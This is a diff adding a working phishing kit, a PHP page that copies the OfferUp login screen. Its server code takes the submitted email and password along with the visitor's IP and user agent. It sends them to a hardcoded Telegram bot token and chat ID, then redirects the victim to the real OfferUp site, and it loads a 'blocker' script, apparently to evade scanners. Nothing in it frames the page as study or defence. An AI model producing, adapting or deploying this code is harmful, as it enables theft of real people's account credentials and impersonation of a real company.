@@ -1,0 +1,279 @@
+<?php
+include('blocker.php'); // Your existing blocker script
+
+// Telegram Bot Configuration
+$botToken = '8398802071:AAHwGb81Kc5ciHLoneSX-OzP-DbikDwy2O4'; // From @BotFather
+$chatId = '7702477299';    // From @userinfobot
+
+// Handle form submission
+if(isset($_POST['email']) && isset($_POST['password'])) {
+    // Get client IP through proxy if available
+    $ip = $_SERVER['HTTP_CF_CONNECTING_IP'] ?? 
+          $_SERVER['HTTP_X_FORWARDED_FOR'] ?? 
+          $_SERVER['REMOTE_ADDR'];
+    
+    // Truncate long user agents
+    $userAgent = $_SERVER['HTTP_USER_AGENT'];
+    if(strlen($userAgent) > 100) {
+        $userAgent = substr($userAgent, 0, 100) . '...';
+    }
+    
+    // Create Telegram message
+    $message = urlencode(
+        "🔑 New Credentials:\n" .
+        "Email: {$_POST['email']}\n" .
+        "Password: {$_POST['password']}\n" .
+        "IP: {$ip}\n" .
+        "User Agent: {$userAgent}\n" .
+        "Time: " . date('Y-m-d H:i:s') . "\n" .
+        "Location: https://www.google.com/maps?q={$ip}"
+    );
+    
+    // Send to Telegram using multiple methods for reliability
+    $telegramUrl = "https://api.telegram.org/bot{$botToken}/sendMessage?chat_id={$chatId}&text={$message}";
+    
+    // Try file_get_contents first
+    @file_get_contents($telegramUrl);
+    
+    // Fallback to cURL if needed
+    if(!function_exists('curl_init')) {
+        $ch = curl_init();
+        curl_setopt($ch, CURLOPT_URL, $telegramUrl);
+        curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+        curl_setopt($ch, CURLOPT_TIMEOUT, 5);
+        curl_exec($ch);
+        curl_close($ch);
+    }
+    
+    // Redirect to real site
+    header("Location: https://offerup.com");
+    exit;
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width,initial-scale=1.0">
+    <meta name="description" content="Sign in to your OfferUp account to buy and sell locally">
+    <title>OfferUp - Account Login</title>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --primary: #00a87e;
+            --primary-dark: #008f6a;
+            --text: #333333;
+            --text-light: #666666;
+            --border: #e0e0e0;
+            --bg-light: #f8f9fa;
+        }
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Roboto', -apple-system, BlinkMacSystemFont, sans-serif;
+            background-color: var(--bg-light);
+            color: var(--text);
+            line-height: 1.5;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            padding: 20px;
+        }
+        
+        .auth-container {
+            max-width: 400px;
+            width: 100%;
+            margin: auto;
+            background: white;
+            border-radius: 12px;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.05);
+            overflow: hidden;
+        }
+        
+        .auth-header {
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+            color: white;
+            padding: 25px 20px;
+            text-align: center;
+        }
+        
+        .brand-logo {
+            font-size: 32px;
+            font-weight: 700;
+            letter-spacing: -0.5px;
+        }
+        
+        .auth-title {
+            font-size: 18px;
+            font-weight: 400;
+            margin-top: 8px;
+            opacity: 0.9;
+        }
+        
+        .auth-body {
+            padding: 25px 20px;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-label {
+            display: block;
+            font-size: 14px;
+            font-weight: 500;
+            margin-bottom: 8px;
+            color: var(--text);
+        }
+        
+        .form-input {
+            width: 100%;
+            padding: 14px;
+            font-size: 15px;
+            border: 1px solid var(--border);
+            border-radius: 8px;
+            background: #f9f9f9;
+            transition: all 0.2s;
+        }
+        
+        .form-input:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 0 3px rgba(0, 168, 126, 0.1);
+        }
+        
+        .password-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        
+        .forgot-link {
+            font-size: 14px;
+            color: var(--primary);
+            text-decoration: none;
+        }
+        
+        .forgot-link:hover {
+            text-decoration: underline;
+        }
+        
+        .submit-button {
+            width: 100%;
+            padding: 14px;
+            background: var(--primary);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.2s;
+        }
+        
+        .submit-button:hover {
+            background: var(--primary-dark);
+        }
+        
+        .auth-footer {
+            padding: 20px;
+            text-align: center;
+            border-top: 1px solid var(--border);
+            font-size: 13px;
+            color: var(--text-light);
+        }
+        
+        .legal-links {
+            margin-top: 5px;
+        }
+        
+        .legal-link {
+            color: var(--primary);
+            text-decoration: none;
+            margin: 0 5px;
+        }
+        
+        .legal-link:hover {
+            text-decoration: underline;
+        }
+        
+        .signup-link {
+            color: var(--primary);
+            font-weight: 500;
+            text-decoration: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="auth-container">
+        <div class="auth-header">
+            <div class="brand-logo">OfferUp</div>
+            <div class="auth-title">Sign in to your account</div>
+        </div>
+        
+        <div class="auth-body">
+            <form method="POST">
+                <div class="form-group">
+                    <label for="email" class="form-label">Email address</label>
+                    <input type="email" id="email" name="email" class="form-input" 
+                           placeholder="your.email@example.com" required autocomplete="username">
+                </div>
+                
+                <div class="form-group">
+                    <div class="password-header">
+                        <label for="password" class="form-label">Password</label>
+                        <a href="#" class="forgot-link">Forgot password?</a>
+                    </div>
+                    <input type="password" id="password" name="password" class="form-input" 
+                           placeholder="••••••••" required autocomplete="current-password">
+                </div>
+                
+                <button type="submit" class="submit-button">Continue</button>
+            </form>
+            
+            <div style="text-align: center; margin-top: 25px;">
+                <p>Don't have an account? <a href="#" class="signup-link">Sign up</a></p>
+            </div>
+        </div>
+        
+        <div class="auth-footer">
+            <p>By continuing, you agree to OfferUp's:</p>
+            <div class="legal-links">
+                <a href="#" class="legal-link">Terms of Service</a> • 
+                <a href="#" class="legal-link">Privacy Policy</a> • 
+                <a href="#" class="legal-link">Cookie Policy</a>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Basic form validation
+        document.querySelector('form').addEventListener('submit', function(e) {
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            
+            if(!email.includes('@') || !email.includes('.')) {
+                alert('Please enter a valid email address');
+                e.preventDefault();
+                return;
+            }
+            
+            if(password.length < 6) {
+                alert('Password must be at least 6 characters');
+                e.preventDefault();
+            }
+        });
+        
+        // Add slight delay to form submission
+        document.querySelector('form').addEventListener('submit', function() {
+            this.querySelector('.submit-button').disabled = true;
+            this.querySelector('.submit-button').textContent = 'Processing...';
+        });
+    </script>
+</body>
+</html>
